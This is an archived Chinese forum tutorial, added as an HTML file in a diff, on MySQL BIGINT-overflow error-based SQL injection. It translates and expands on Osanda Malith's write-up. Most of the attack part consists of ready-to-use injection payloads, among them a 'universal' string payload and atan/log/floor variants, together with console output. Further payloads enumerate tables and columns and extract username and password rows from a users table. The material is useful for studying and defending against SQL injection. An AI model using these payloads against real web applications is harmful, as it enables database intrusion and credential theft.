@@ -1,0 +1,260 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>mysql大整数溢出报错--教科书般的注入教程</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>mysql大整数溢出报错--教科书般的注入教程</h1>
+
+<div class="meta">
+
+作者：issin
+
+<br>
+
+发布时间：2015-07-17 16:29:54
+
+<br>
+
+浏览：6110
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">mysql大整数溢出报错--教科书般的注入教程</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-07-17 16:29:54</span>
+<span class="meta_comments"><a href="articles-30705.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-7062.html" title="issin" rel="author" class="article-meta-data"><i class="fa fa-user"></i>issin</a></span>
+                        <span class="meta_eyes">6110</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">早上刷了刷推特，看到mysql的一个新型报错。就过去看了看。<br>
+注入方式倒不是很新颖，主要内容挺充实的。适合新手学习。建立起框架体系。就翻译下关键点，随便谈谈自己的理解吧。<br>
+<br>
+作者:Osanda Malith<br>
+是的，exploit-db 那篇 mysql insert delete update 注入的paper就是他写的。14年5月。<br>
+<br>
+作者授人以渔，从挖掘到最大利用化详细的给我们讲解了一个报错注入的exploit。<br>
+mysql版本限制:MySQL versions 5.5.5 and above only.<br>
+<br>
+首先从sql的数据类型说起,这里用到的是一些整数:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1507/150717150381285f7d80b5eb52.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1507/150717150381285f7d80b5eb52.png" class="size-full visible animated" width="480px"></a></div><div id="code0"><pre><code class="csharp"># In decimal<br>
+<br>
+mysql&gt; select 18446744073709551615+1;<br>
+ERROR 1690 (22003): BIGINT UNSIGNED value is out of range in '(18446744073709551615 + 1)'<br>
+<br>
+# In binary<br>
+<br>
+mysql&gt; select cast(b'1111111111111111111111111111111111111111111111111111111111111111' as unsigned)+1;<br>
+ERROR 1690 (22003): BIGINT UNSIGNED value is out of range in '(cast(0xffffffffffffffff as unsigned) + 1)'<br>
+<br>
+# In hex<br>
+<br>
+mysql&gt; select cast(x'FFFFFFFFFFFFFFFF' as unsigned)+1;<br>
+ERROR 1690 (22003): BIGINT UNSIGNED value is out of range in '(cast(0xffffffffffffffff as unsigned) + 1)'</code></pre></div>我们发现用10进制，2进制和16进制测试，均溢出。<br>
+接着我们为了省写，可以用按位取反0来等价bigint的最大正数边界。<div id="code1"><pre><code class="csharp">mysql&gt; select ~0;<br>
++----------------------+<br>
+| ~0&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; |<br>
++----------------------+<br>
+| 18446744073709551615 |<br>
++----------------------+<br>
+1 row in set (0.00 sec)</code></pre></div>上面的2处回显比较有意思，可以思考下。<br>
+<br>
+接着我们用一个非集合的一个特性：<div id="code2"><pre><code class="csharp">mysql&gt; select (select*from(select user())x);<br>
++-------------------------------+<br>
+| (select*from(select user())x) |<br>
++-------------------------------+<br>
+| root@localhost&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; |<br>
++-------------------------------+<br>
+1 row in set (0.00 sec)<br>
+<br>
+# Applying logical negation<br>
+<br>
+mysql&gt; select !(select*from(select user())x);<br>
++--------------------------------+<br>
+| !(select*from(select user())x) |<br>
++--------------------------------+<br>
+|&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;1 |<br>
++--------------------------------+<br>
+1 row in set (0.00 sec)</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1507/1507171549ae6c17922ba64c04.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1507/1507171549ae6c17922ba64c04.png" class="size-full visible animated" width="480px"></a></div><br>
+这里我自己拓展测试后总结一下，我们<font color="Red"><strong> !字符串 = 1， !数字 = 0,当然贱贱的数学都是有特例的&nbsp;&nbsp;!0 = 1 </strong></font><br>
+<br>
+<br>
+根据上面2点，我们就可以来构造我们的注入了。剩下的就只是加法减法的问题了.<div id="code3"><pre><code class="csharp">mysql&gt; select ~0+!(select*from(select user())x);<br>
+ERROR 1690 (22003): BIGINT value is out of range in '(~(0) + (not((select 'root@localhost' from dual))))'</code></pre></div>上面我们可以看到，bigint最大值+1 回显出表达式。这里我们可以这样理解，我们做加减乘除，运算法则首先乘除是吧。<br>
+这里的子查询就类似乘除.那么可靠的回显得到，下面就是我最喜欢的花式玩法了。向来我的目标是一个error注入出整个table。<br>
+<br>
+同样我们也可以下边界溢出。为什么这么做，在mysql测试时，我们加法减法溢出都可以的。<font color="Red">但是在web应用中我们很多时候+被url解码成一个空格，所以用减号显然更方便嘛。</font><br>
+下面是作者构造的几个payload。当然，我们私下可以构造更多，特别是怎么把select消去。大家自己去玩耍吧。<div id="code4"><pre><code class="csharp">!(select*from(select user())x)-~0&nbsp; &nbsp;# 1-最大值<br>
+ <br>
+(select(!x-~0)from(select(select user())x)a) <br>
+ <br>
+(select!x-~0.from(select(select user())x)a) </code></pre></div>一般注入分为4个方向：select insert delete update. 然后就是注入点的各种位置。老生常谈，不再赘述.<br>
+比较万能的字符payload:<br>
+<strong><font color="Red">' or&nbsp;&nbsp;!(select*from(select user())x)-~0 or '</font></strong><br>
+<br>
+上面4种注入随便往输入点丢。(数字型相应调整，更简单)<div id="code5"><pre><code class="csharp">mysql&gt; select host from mysql.user where 1=1 ;<br>
++---------------+<br>
+| host&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; |<br>
++---------------+<br>
+| 127.0.0.1&nbsp; &nbsp;&nbsp;&nbsp;|<br>
+| 192.168.1.%&nbsp; &nbsp;|<br>
+| 192.168.1.228 |<br>
+| ::1&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;|<br>
+| localhost&nbsp; &nbsp;&nbsp;&nbsp;|<br>
+| localhost&nbsp; &nbsp;&nbsp;&nbsp;|<br>
+| localhost&nbsp; &nbsp;&nbsp;&nbsp;|<br>
+| repo&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; |<br>
++---------------+<br>
+8 rows in set (0.00 sec)<br>
+<br>
+mysql&gt; select host from mysql.user where 1='' or !(select*from(select user())x)-~0 or '' ;<br>
+ERROR 1690 (22003): BIGINT UNSIGNED value is out of range in '((not((select 'root@localhost' from dual))) - ~(0))'<br>
+mysql&gt; update mysql.user set host='' or !(select*from(select user())x)-~0 or '' where host='repo';<br>
+ERROR 1690 (22003): BIGINT UNSIGNED value is out of range in '((not((select 'root@localhost' from dual))) - ~(0))'<br>
+mysql&gt; insert into mysql.user (host) values ('' or !(select*from(select user())x)-~0 or '') ;<br>
+ERROR 1690 (22003): BIGINT UNSIGNED value is out of range in '((not((select 'root@localhost' from dual))) - ~(0))'<br>
+mysql&gt; delete from mysql.user where host='' or !(select*from(select user())x)-~0 or '';<br>
+ERROR 1690 (22003): BIGINT UNSIGNED value is out of range in '((not((select 'root@localhost' from dual))) - ~(0))'</code></pre></div>注意上面都是1-最大值=下边界溢出的情况<br>
+根据我们上面的公式，可以知道有种情况不能注入出。比如注入处结果数字，比如蛋疼用length函数啊，密码是数字啊，不一而足.<div id="code6"><pre><code class="csharp">mysql&gt; select host from mysql.user where 1='' or !(select*from(select length(user()))x)-~0 or '' ;</code></pre></div>作为强迫症，这种情况肯定不能忍受.所以有了下面的改进版payload.<div id="code7"><pre><code class="csharp">select !atan((select*from(select user())a))-~0; <br>
+select !log((select*from(select user())a))-~0;<br>
+select !floor((select*from(select user())a))-~0;</code></pre></div>相应的字符万能payload：<br>
+' or !atan((select*from(select user())a))-~0 or '<br>
+<br>
+下面就是实际生产如何获取数据了.<br>
+老生常谈:<div id="code8"><pre><code class="csharp">#获取表名<br>
+!(select*from(select table_name from information_schema.tables where table_schema=database() limit 0,1)x)-~0<br>
+#获取列名<br>
+select !(select*from(select column_name from information_schema.columns where table_name='users' limit 0,1)x)-~0;<br>
+获取数据:<br>
+!(select*from(select concat_ws(':',id, username, password) from users limit 0,1)x)-~0;</code></pre></div>获取每行,用好limit.<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1507/1507171559828d0090641f6237.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1507/1507171559828d0090641f6237.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+上面那个table很熟悉呀，我赌一毛钱是Osanda Malith一年前讲解insert等注入用的table。<br>
+<br>
+<br>
+接着就是我们的终极目标，一个error注入点，我还你整个table;<br>
+然而现实是残酷的，由于mysql的特性，吃掉了一部分结果。输出的不是很全。(所以oracle和mssql很有优越性啊)<br>
+当然，如果注入点事union base的。mysql的返回也是很全的.这篇文章我们只谈error base.<br>
+下面是作者的payload，用的时候稍微改改就好了<div id="code9"><pre><code class="csharp">!(select*from(select(concat(@:=0,(select count(*)from`information_schema`.columns where table_schema=database()and@:=concat(@,0xa,table_schema,0x3a3a,table_name,0x3a3a,column_name)),@)))x)-~0<br>
+<br>
+(select(!x-~0)from(select(concat (@:=0,(select count(*)from`information_schema`.columns where table_schema=database()and@:=concat (@,0xa,table_name,0x3a3a,column_name)),@))x)a)<br>
+<br>
+(select!x-~0.from(select(concat (@:=0,(select count(*)from`information_schema`.columns where table_schema=database()and@:=concat (@,0xa,table_name,0x3a3a,column_name)),@))x)a)</code></pre></div>作者萌萌哒的用控制变量法做了2次实验。得到数据的行数与table数据成正相关.(做完类似实验后，我同意他的说法)<br>
+<br>
+作者总结到,不一定只能用取反，不一定只能用加减法。只要上下溢出bigint，就可以子查询出结果。下面是他手贱异或算法的结果.(为什么手贱，因为劳资看了会，结果推出了悖论，纠结了半小时)<div id="code10"><pre><code class="csharp">mysql&gt; select !1-0^222;<br>
+ERROR 1690 (22003): BIGINT UNSIGNED value is out of range in '((not(1)) - (0 ^ 222))'<br>
+mysql&gt; select !(select*from(select user())a)-0^222;<br>
+ERROR 1690 (22003): BIGINT UNSIGNED value is out of range in '((not((select 'root@localhost' from dual))) - (0 ^ 222))'</code></pre></div>注意^不是幂算法，是按位异或的意思。先列成二进制， 然后看起来就很明了.<br>
+我的脑残测试:<div id="code11"><pre><code class="csharp">select 225-0^222;#输出3，我理解为 等价225-222=3<br>
+select 1-0^222 ;不应该 = 1-222=-221么&nbsp;&nbsp;可以mysql他喵的溢出<br>
+最后测试是只要前面数字小于222就他喵的溢出，难道是个以222为界的分界函数?</code></pre></div>算了，不管了.路过的大神明白的帮我解释下哈.<br>
+<br>
+相关资料:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fosandamalith.wordpress.com%2F2015%2F07%2F08%2Fbigint-overflow-error-based-sql-injection%2F" target="_blank">https://osandamalith.wordpress.com/2015/07/08/bigint-overflow-error-based-sql-injection/</a><br>
+<br>
+顺便给出osanda malith以前的文章吧.oracle,mssql也可以这种花样玩法的. 有机会整理下.发出来<br>
+大牛以前的paper:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.exploit-db.com%2Fdocs%2F33253.pdf" target="_blank">https://www.exploit-db.com/docs/33253.pdf</a><br>
+乌云小伙伴的翻译:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdrops.wooyun.org%2Ftips%2F2078" target="_blank">http://drops.wooyun.org/tips/2078</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/70/62_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7062.html"><span>issin</span></a><span class="posts">7篇文章</span><span class="posts">42篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
